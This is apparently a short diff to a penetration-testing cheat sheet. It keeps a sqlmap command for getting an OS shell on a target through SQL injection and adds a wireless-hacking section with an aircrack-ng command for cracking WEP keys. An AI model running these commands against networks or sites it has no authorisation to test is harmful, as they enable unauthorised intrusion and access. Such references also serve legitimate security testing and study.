@@ -1395,3 +1395,8 @@ Metasploit:
 `sqlmap -u "http://vulnwebsite/sectionA.php?id=1" --cookie="[cookie]" -D Database -T Table --os-shell` (Get a Shell)
 
 
+# Hacking Wireless Networks
+
+**Crack WEB Keys**
+
+`aircrack-ng file.cap `
